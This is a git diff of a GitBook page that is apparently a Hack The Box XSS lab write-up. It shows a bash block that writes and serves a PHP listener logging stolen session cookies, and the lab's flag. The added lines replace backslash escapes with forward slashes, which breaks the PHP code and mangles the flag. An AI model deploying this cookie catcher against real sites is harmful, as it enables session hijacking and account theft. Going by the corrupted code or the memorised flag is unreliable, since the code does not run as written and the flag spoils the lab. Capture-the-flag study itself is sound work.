@@ -1,4 +1,4 @@
----
+﻿---
 icon: code
 ---
 
@@ -23,7 +23,7 @@ Apply the skills you learned in this module to achieve the following:
 {% code overflow="wrap" %}
 ```bash
 mkdir /tmp/xss && cd /tmp/xss
-echo "<?php if (isset(\$_GET['c'])) { \$file = fopen('log.txt', 'a+'); fputs(\$file, 'Cookie: ' . \$_GET['c'] . \"\n\"); fclose(\$file); } ?>" > index.php
+echo "<?php if (isset(/$_GET['c'])) { /$file = fopen('log.txt', 'a+'); fputs(/$file, 'Cookie: ' . /$_GET['c'] . /"/n/"); fclose(/$file); } ?>" > index.php
 sudo php -S 0.0.0.0:80
 ```
 {% endcode %}
@@ -38,6 +38,6 @@ sudo php -S 0.0.0.0:80
 
 <figure><img src="../../../../../.gitbook/assets/image (41).png" alt=""><figcaption></figcaption></figure>
 
-* HTB{cr055\_5173\_5cr1p71n6\_n1nj4}
+* HTB{cr055/_5173/_5cr1p71n6/_n1nj4}
 
 </details>
